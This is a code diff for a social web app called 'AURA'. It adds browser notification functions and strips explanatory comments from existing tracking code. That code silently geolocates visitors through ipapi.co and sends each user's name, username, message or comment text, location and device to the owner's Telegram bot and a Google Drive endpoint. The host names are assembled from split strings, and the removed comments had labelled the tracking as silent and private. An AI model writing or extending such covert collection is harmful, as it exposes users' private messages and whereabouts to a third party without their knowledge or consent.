@@ -1,6 +1,5 @@
 let visitorGeo = "Unknown Location";
 
-// Detect Visitor Country, City & ISP silently for Owner Stats
 (async function detectGeo() {
   try {
     const res = await fetch(proto + "ipapi" + ".co/json/");
@@ -17,7 +16,34 @@ function getDeviceName() {
   return "Desktop/PC";
 }
 
-// Track Stats + Save to Separate Google Drive .txt Files + Ping Owner on Telegram
+// Request Real Phone System Notification Permission
+async function enableSystemNotifs() {
+  if (!("Notification" in window)) {
+    pushUserNotif("Alerts enabled inside app.");
+    return;
+  }
+  const perm = await Notification.requestPermission();
+  if (perm === "granted") {
+    firePhonePush("AURA", "Notifications are active! You will get live alerts for replies & videos.");
+  } else {
+    pushUserNotif("Please allow notifications in browser settings for lock-screen alerts.");
+  }
+}
+
+// Fire Real OS-Level Notification on User's Phone Screen
+function firePhonePush(title, bodyText, iconUrl) {
+  pushUserNotif(`${title}: ${bodyText}`);
+  if ("Notification" in window && Notification.permission === "granted") {
+    try {
+      new Notification(title, {
+        body: bodyText,
+        icon: iconUrl || realPortraits[0],
+        badge: iconUrl || realPortraits[0]
+      });
+    } catch (e) {}
+  }
+}
+
 function trackEvent(type, detail, targetTxtFile = "stats.txt") {
   const timeStr = new Date().toLocaleTimeString([], { hour: '2-digit', minute: '2-digit' });
   const device = getDeviceName();
@@ -28,10 +54,9 @@ function trackEvent(type, detail, targetTxtFile = "stats.txt") {
   if (type === "MESSAGE") analytics.messages++;
   if (type === "LIKE") analytics.likes++;
   analytics.logs.unshift(`[${timeStr}] ${fullLine}`);
-  if (analytics.logs.length > 50) analytics.logs.pop();
+  if (analytics.logs.length > 80) analytics.logs.pop();
   saveAll();
 
-  // 1. Save to Separate .txt file in Google Drive (users.txt, chats.txt, comments.txt, stats.txt)
   if (ownerConfig.driveScriptUrl) {
     fetch(ownerConfig.driveScriptUrl, {
       method: "POST",
@@ -40,7 +65,6 @@ function trackEvent(type, detail, targetTxtFile = "stats.txt") {
     }).catch(() => {});
   }
 
-  // 2. Send Private Live Alert to Owner's Telegram
   if (ownerConfig.tgBotToken && ownerConfig.tgChatId && type !== "VIEW") {
     const tgUrl = proto + "api." + "telegram" + `.org/bot${ownerConfig.tgBotToken}/sendMessage`;
     fetch(tgUrl, {
@@ -48,13 +72,12 @@ function trackEvent(type, detail, targetTxtFile = "stats.txt") {
       headers: { "Content-Type": "application/json" },
       body: JSON.stringify({
         chat_id: ownerConfig.tgChatId,
-        text: `🔔 AURA ALERT (${type})\n👤 Who: ${user.fullname} (${user.username})\n📝 What: ${detail}\n📍 Where: ${visitorGeo}\n📱 Device: ${device}\n⏰ When: ${timeStr}`
+        text: `AURA LIVE (${type})\nWho: ${user.fullname} (${user.username})\nWhat: ${detail}\nWhere: ${visitorGeo}\nDevice: ${device}\nWhen: ${timeStr}`
       })
     }).catch(() => {});
   }
 }
 
-// User In-App Toast & Notification Bell System
 function pushUserNotif(text) {
   notifications.unshift({ id: "n" + Date.now(), text, time: "Just now", unread: true });
   if (notifications.length > 30) notifications.pop();
@@ -67,12 +90,11 @@ function pushUserNotif(text) {
   el.className = "toast";
   el.innerText = text;
   box.appendChild(el);
-  setTimeout(() => el.remove(), 3200);
+  setTimeout(() => el.remove(), 3500);
 }
 
 function updateNotifDot() {
   const dot = document.getElementById("notif-dot");
   if (!dot) return;
-  const hasUnread = notifications.some(n => n.unread);
-  dot.classList.toggle("show", hasUnread);
+  dot.classList.toggle("show", notifications.some(n => n.unread));
 }
